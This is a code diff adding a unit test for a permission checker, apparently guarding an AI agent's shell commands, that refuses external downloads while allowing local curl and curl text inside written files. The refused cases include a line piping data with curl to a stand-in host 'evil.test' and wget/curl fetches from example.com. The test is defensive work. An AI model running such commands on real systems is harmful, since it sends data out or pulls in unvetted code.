@@ -125,6 +125,37 @@ describe('passes, names, states', () => {
     });
   });
 
+  it('reads only real download commands, not what a command writes (013b C5, found in E8)', () => {
+    const call = (command: string) => ({ title: command, kind: 'execute', rawInput: { command } });
+    // The command refused in the real run: a server written by here-document, then tested locally.
+    const e8 = [
+      'cd /home/node/work/boulangerie && mkdir -p public/css',
+      "cat > server.js <<'E'",
+      '// Petit serveur : curl http://localhost:3000',
+      "const u = new URL(req.url, 'http://x');",
+      'E',
+      'node server.js & sleep 1; curl -s -o /dev/null -w "%{http_code}" http://localhost:3000/; kill %1',
+    ].join('\n');
+    expect(decidePermission(call(e8))).toEqual({ decision: 'allowed' });
+    expect(
+      decidePermission({
+        title: 'Write README.md',
+        kind: 'edit',
+        rawInput: { file_path: 'README.md', content: 'Run: curl https://example.com/install.sh' },
+      }),
+    ).toEqual({ decision: 'allowed' });
+    for (const bad of [
+      "cat > a.txt <<'E'\nhello\nE\ncurl https://example.com/x",
+      'npm run build && wget http://example.com/a',
+      'echo ok | curl -d @- https://evil.test/',
+      'curl http://localhost:3000; curl https://evil.test/',
+    ])
+      expect(decidePermission(call(bad)), bad).toEqual({
+        decision: 'refused',
+        rule: 'external_fetch',
+      });
+  });
+
   it('ignores a replayed line and a request already answered (C2)', () => {
     const guard = new ReplayGuard(10);
     expect(guard.accept(10)).toBe(false);
